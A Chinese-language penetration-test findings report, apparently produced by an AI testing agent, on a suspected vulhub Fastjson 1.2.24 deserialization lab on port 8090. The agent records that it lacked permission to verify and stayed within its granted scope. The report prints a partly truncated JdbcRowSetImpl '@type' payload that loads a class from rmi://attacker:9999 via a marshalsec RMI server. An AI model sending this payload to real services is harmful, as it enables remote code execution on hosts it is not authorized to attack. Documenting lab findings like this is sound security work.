@@ -1,0 +1,42 @@
+## 结论
+
+**技术栈（推断，证据充分）**：`target:8090` 是一个 **Fastjson 演示服务**，高度疑似 vulhub 的 **fastjson 1.2.24 RCE 靶场**（CVE-2017-18349 环境）。
+
+**漏洞状态：无法验证（NOT_EXECUTED）** —— 验证能力 `verify / cve_check` 未授予，无法发送 `@type` 反序列化 payload。不是"没发现漏洞"，是"没能力验证"。
+
+## 证据
+
+| 项 | 事实 | 来源 |
+|---|---|---|
+| 端口 | `8090/tcp` 开放，服务指纹未识别（nmap 返回 opsmessaging? 存疑） | `nmap_scan` |
+| 响应 | `HTTP 200`，`Content-Type: application/json;charset=UTF-8`，无 `Server` 头 | `http_probe` |
+| 样例数据 | `{"age":25,"name":"Bob"}`（28 字节） | `http_probe` |
+| 路由行为 | `/` 与 `/error` 返回完全相同的 200 + 同一 JSON → 单端点/通配路由，未暴露 actuator、error 页等其它面 | `http_probe` ×2 |
+| 环境比对 | 本地知识库 `fastjson__1.2.24-rce`：vulhub 环境"访问 `http://your-ip:8090` 即可看到 JSON 格式的输出"，POST 更新 `{"name","age"}` —— 端口、协议、数据结构三者吻合 | `knowledge_query` + `knowledge_read` |
+
+**指纹能证实组件，不能证伪组件**：`{"age":25,"name":"Bob"}` 是 fastjson 官方 demo 固定样例，但 GET 请求本身不含任何 fastjson 特征，所以这是**推断**而非已验证。
+
+## 无法验证的项及原因
+
+1. **CVE-2017-18349（fastjson ≤1.2.24 autoType RCE）**
+   - `cve_check` 返回：`CAPABILITY_NOT_GRANTED: 能力 verify 未授予（模式 cve_check.probe）；当前已授予： recon`
+   - 复现所需 payload（供授权后执行）：
+     ```
+     POST / HTTP/1.1
+     Content-Type: application/json
+
+     {"b":{"@type":"com.sun.rowset.JdbcRowSetImpl",
+           "dataSourceName":"rmi://attacker:9999/TouchFile","autoType... "autoCommit":true}}
+     ```
+     （前置：marshalsec RMIRefServer 监听 + 远程 `TouchFile.class`；需出网/回连能力）
+2. **CVE-2022-25845（fastjson 1.2.83 `jar:` 协议）** —— 同上，`verify` 未授予。
+3. **版本号确认** —— 无 `/actuator`、无错误页泄漏、无 `Server` 头；仅凭样例数据无法区分 1.2.24 / 1.2.47 等同族环境。
+4. **回连类验证（JNDI/RMI）** —— `callback` 能力未授予，即使有 `verify` 也只能做无损判据。
+
+## 未覆盖项
+
+- POST 语义探测（`http_probe` 仅 GET，无法触发 `@type` 解析路径）
+- 8090 之外的端口（授权仅此一个）
+- 该服务的其它 HTTP 方法与头（Host 覆写、TRACE 等）
+
+**建议**：申请 `verify`（cve_check.probe）能力后，按 §2.5 把 fastjson 的验证器各跑一遍即可闭环；如需 JNDI 链再申请 `callback`。
